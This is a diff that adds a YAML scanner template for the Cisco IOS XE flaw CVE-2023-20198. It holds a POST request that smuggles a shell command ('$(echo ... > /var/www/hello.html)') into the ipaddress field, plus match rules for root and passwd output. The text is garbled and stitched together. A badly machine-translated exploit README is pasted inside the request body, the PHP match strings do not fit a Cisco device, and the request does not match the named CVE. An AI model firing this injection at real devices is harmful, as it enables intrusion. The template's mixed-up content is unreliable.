@@ -1,0 +1,129 @@
+Id:
+VulnIde: 'vuln-Tss-5900'
+Name: 'Cisco IOS XE 未授权创建管理员漏洞（CVE-2023-20198）'
+CVEId: 'CVE-2023-20198'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/webui/rest/softwareMgmt/installAdd'
+    Headers: |-
+      Cookie: Auth=<cookie from valid auth>
+      X-Csrf-Token: <token from /webui/rest/getDeviceCapability>
+    PostData: |-
+      {"installMethod":"tftp","ipaddress":"1000:1000:1000: $(echo hello world > /var/www/hello.html)","operation_type":"SMU","filePath":"test","fileSystem":"flash:"}
+      '''
+      # more:
+      # https://www.picussecurity.com/resource/blog/cve-2023-20198-actively-exploited-cisco-ios-xe-zero-day-vulnerability
+      # https://www.tenable.com/blog/cve-2023-20198-zero-day-vulnerability-in-cisco-ios-xe-exploited-in-the-wild
+      # https://twitter.com/leak_ix/status/1718323987623633035
+      #UTE-2023-20198
+      UTE-2023-20198的利用漏洞
+      ##描述
+      UTE-2023-20198的特征是路径验证不正确，无法绕过Nginx过滤以在不需要身份验证的情况下到达“webui_wsma_http”网络端点。<br>
+      通过绕过对端点的身份验证，攻击者可以执行任意思科IOS命令或使用特权15权限发布配置更改。<br>
+      思科对之前未公开的漏洞的活跃利用情况的调查显示，威胁行为者首先利用UTE-2023-20198添加特权级别为15的新用户。进一步的攻击涉及利用UTE-2023-20273升级到底层Linux操作系统“根”用户以促进植入。<br>
+      此收件箱利用UTE-2023-20198来利用两个不同的HTML肥皂端点：<br>
+      漏洞检查、配置和命令执行选项都针对“isco：wsma-exec”的肥皂端点，以将命令插入到“execCLI”元素标记中。<br>
+      添加用户选项针对' isco：wsma-connect '肥皂端点，以发出配置更改并添加Friendge 15帐户。此端点可以用于进行其他配置更改，但这超出了此收件箱的范围。<br>
+      滥用&#39; isco：wsma-exec &#39;肥皂端点来自核心模板<br>
+      滥用&#39; isco：wsma-connect &#39;肥皂端点来自horizont 3ai收件箱<br>
+      注：我没有为此CVS进行任何原始研究或收件箱开发。请参阅参考文献部分了解信用。
+      ##用途
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Cisco IOS XE 未授权创建管理员漏洞（CVE-2023-20198）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EUTE-2023-20198%3C/h1%3E
+  %3Cp%3EUTE-2023-20198的利用漏洞%3C/p%3E
+  %3Ch3%3E描述%3C/h3%3E
+  %3Cp%3EUTE-2023-20198的特征是路径验证不正确，无法绕过Nginx过滤以在不需要身份验证的情况下到达“webui_wsma_http”网络端点。%3C!-- raw HTML omitted --%3E%3Cbr%3E
+  通过绕过对端点的身份验证，攻击者可以执行任意思科IOS命令或使用特权15权限发布配置更改。%3C!-- raw HTML omitted --%3E%3Cbr%3E
+  思科对之前未公开的漏洞的活跃利用情况的调查显示，威胁行为者首先利用UTE-2023-20198添加特权级别为15的新用户。进一步的攻击涉及利用UTE-2023-20273升级到底层Linux操作系统“根”用户以促进植入。%3C!-- raw HTML omitted --%3E%3C/p%3E
+  %3Cp%3E此收件箱利用UTE-2023-20198来利用两个不同的HTML肥皂端点：%3C!-- raw HTML omitted --%3E%3Cbr%3E
+  漏洞检查、配置和命令执行选项都针对“isco：wsma-exec”的肥皂端点，以将命令插入到“execCLI”元素标记中。%3C!-- raw HTML omitted --%3E%3Cbr%3E
+  添加用户选项针对' isco：wsma-connect '肥皂端点，以发出配置更改并添加Friendge 15帐户。此端点可以用于进行其他配置更改，但这超出了此收件箱的范围。%3C!-- raw HTML omitted --%3E%3C/p%3E
+  %3Cp%3E滥用' isco：wsma-exec '肥皂端点来自核心模板%3C!-- raw HTML omitted --%3E%3Cbr%3E
+  滥用' isco：wsma-connect '肥皂端点来自horizont 3ai收件箱%3C!-- raw HTML omitted --%3E%3C/p%3E
+  %3Cp%3E注：我没有为此CVS进行任何原始研究或收件箱开发。请参阅参考文献部分了解信用。%3C/p%3E
+  %3Ch3%3E用途%3C/h3%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eusage: exploit.py [-h] (-t targetIP | -l targetFile) [-https] (-c | -g | -e command | -a | -d) [-u newUserName] [-p newUserPass] [-o outputFile] [-v]
+  CVE-2023-20198 Exploit PoC
+  opti
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-10662）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=110662
+  https://github.com/smokeintheshell/CVE-2023-20198
+  https://gist.github.com/rashimo/a0ef01bc02e5e9fdf46bc4f3b5193cbf
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Cisco IOS XE 未授权创建管理员漏洞（CVE-2023-20198）
+    Description: |
+      【语料描述】Cisco IOS XE 未授权创建管理员漏洞（CVE-2023-20198）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EUTE-2023-20198%3C/h1%3E
+      %3Cp%3EUTE-2023-20198的利用漏洞%3C/p%3E
+      %3Ch3%3E描述%3C/h3%3E
+      %3Cp%3EUTE-2023-20198的特征是路径验证不正确，无法绕过Nginx过滤以在不需要身份验证的情况下到达“webui_wsma_http”网络端点。%3C!-- raw HTML omitted --%3E%3Cbr%3E
+      通过绕过对端点的身份验证，攻击者可以执行任意思科IOS命令或使用特权15权限发布配置更改。%3C!-- raw HTML omitted --%3E%3Cbr%3E
+      思科对之前未公开的漏洞的活跃利用情况的调查显示，威胁行为者首先利用UTE-2023-20198添加特权级别为15的新用户。进一步的攻击涉及利用UTE-2023-20273升级到底层Linux操作系统“根”用户以促进植入。%3C!-- raw HTML omitted --%3E%3C/p%3E
+      %3Cp%3E此收件箱利用UTE-2023-20198来利用两个不同的HTML肥皂端点：%3C!-- raw HTML omitted --%3E%3Cbr%3E
+      漏洞检查、配置和命令执行选项都针对“isco：wsma-exec”的肥皂端点，以将命令插入到“execCLI”元素标记中。%3C!-- raw HTML omitted --%3E%3Cbr%3E
+      添加用户选项针对' isco：wsma-connect '肥皂端点，以发出配置更改并添加Friendge 15帐户。此端点可以用于进行其他配置更改，但这超出了此收件箱的范围。%3C!-- raw HTML omitted --%3E%3C/p%3E
+      %3Cp%3E滥用' isco：wsma-exec '肥皂端点来自核心模板%3C!-- raw HTML omitted --%3E%3Cbr%3E
+      滥用' isco：wsma-connect '肥皂端点来自horizont 3ai收件箱%3C!-- raw HTML omitted --%3E%3C/p%3E
+      %3Cp%3E注：我没有为此CVS进行任何原始研究或收件箱开发。请参阅参考文献部分了解信用。%3C/p%3E
+      %3Ch3%3E用途%3C/h3%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eusage: exploit.py [-h] (-t targetIP | -l targetFile) [-https] (-c | -g | -e command | -a | -d) [-u newUserName] [-p newUserPass] [-o outputFile] [-v]
+      CVE-2023-20198 Exploit PoC
+      opti
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-10662）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-10662)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-10662). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
